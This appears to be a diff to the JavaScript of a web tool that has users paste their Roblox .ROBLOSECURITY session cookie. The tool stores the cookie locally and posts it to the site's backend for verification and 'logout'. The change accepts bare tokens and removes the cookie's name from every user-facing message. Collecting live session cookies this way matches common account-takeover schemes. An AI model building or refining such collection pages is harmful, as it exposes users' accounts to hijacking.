@@ -734,9 +734,24 @@
           }
         }
 
+        function normalizeCookieInput(rawValue) {
+          let cleaned = String(rawValue || "").trim().replace(/^['"]|['"]$/g, "").replace(/;+$/, "").trim();
+          if (!cleaned) {
+            return "";
+          }
+          if (cleaned.startsWith(COOKIE_PREFIX)) {
+            return cleaned;
+          }
+          return COOKIE_PREFIX + cleaned;
+        }
+
         function isValidCookieFormat(rawValue) {
-          const trimmed = rawValue.trim();
-          return trimmed.startsWith(COOKIE_PREFIX) && trimmed.length > COOKIE_PREFIX.length;
+          const normalized = normalizeCookieInput(rawValue);
+          if (!normalized || normalized.length <= COOKIE_PREFIX.length) {
+            return false;
+          }
+          const token = normalized.slice(COOKIE_PREFIX.length).trim();
+          return token.length >= 20 && !/[\r\n;\x00-\x1f\x7f]/.test(token);
         }
 
         function showToast(message, variant) {
@@ -806,11 +821,11 @@
           if (isValidCookieFormat(value)) {
             statusLine.classList.add("is-valid");
             setIcon(statusIconSlot, "valid");
-            statusText.textContent = overrideMessage || "Valid .ROBLOSECURITY cookie";
+            statusText.textContent = overrideMessage || "Valid cookie ready";
           } else {
             statusLine.classList.add("is-invalid");
             setIcon(statusIconSlot, "warn");
-            statusText.textContent = overrideMessage || "Expected prefix: .ROBLOSECURITY=";
+            statusText.textContent = overrideMessage || "Paste a complete cookie value";
           }
 
           storageState.textContent = options && options.saved ? "Saved locally" : "Not saved";
@@ -886,12 +901,12 @@
             const value = cookieInput.value;
             if (isValidCookieFormat(value)) {
               const saved = safeStorageSet(value);
-              updateUI({ saved: saved, overrideMessage: "Valid cookie saved" });
-              showToast("Valid .ROBLOSECURITY cookie saved.");
+              updateUI({ saved: saved, overrideMessage: "Cookie saved locally" });
+              showToast("Cookie validated and saved.");
             } else {
               safeStorageSet("");
               updateUI({ saved: false });
-              showToast("Cookie must start with .ROBLOSECURITY=", "warn");
+              showToast("Paste a complete cookie value.", "warn");
             }
           }, 0);
         });
@@ -903,17 +918,18 @@
             return;
           }
 
-          const storedCookie = cookieInput.value.trim() || safeStorageGet();
-          if (!isValidCookieFormat(storedCookie)) {
+          const rawCookie = cookieInput.value.trim() || safeStorageGet();
+          if (!isValidCookieFormat(rawCookie)) {
             clearSessionSummary();
             updateUI({
               saved: false,
               overrideState: "error",
-              overrideMessage: "Paste a valid .ROBLOSECURITY= cookie first"
+              overrideMessage: "Paste a valid cookie value first"
             });
-            showToast("Invalid or missing .ROBLOSECURITY cookie.", "error");
+            showToast("Invalid or missing cookie value.", "error");
             return;
           }
+          const storedCookie = normalizeCookieInput(rawCookie);
 
           clearTimeout(tempStatusTimer);
           refreshBtn.disabled = true;
@@ -952,11 +968,11 @@
             sessionNote.textContent = idPart + tokenText + (timeLabel ? " · " + timeLabel : "");
             sessionSummary.hidden = false;
 
-            const saved = safeStorageSet(storedCookie);
+            const saved = safeStorageSet(rawCookie);
             updateUI({ saved: saved, overrideMessage: tokenText + " · @" + data.username });
             showToast(tokenText + " — verified @" + data.username);
           } catch (err) {
-            const saved = safeStorageGet() === storedCookie;
+            const saved = safeStorageGet() === rawCookie;
             const msg = err && err.message ? err.message : "Could not verify cookie.";
             updateUI({
               saved: saved,
@@ -988,6 +1004,7 @@
           let toastVariant = "valid";
 
           if (isValidCookieFormat(storedCookie)) {
+            const normalizedLogoutCookie = normalizeCookieInput(storedCookie);
             try {
               const response = await fetch("/api/logout", {
                 method: "POST",
@@ -995,7 +1012,7 @@
                   "Content-Type": "application/json",
                   "X-Requested-With": "ImmoXshock"
                 },
-                body: JSON.stringify({ cookie: storedCookie })
+                body: JSON.stringify({ cookie: normalizedLogoutCookie })
               });
               const data = await response.json().catch(function () {
                 return {};
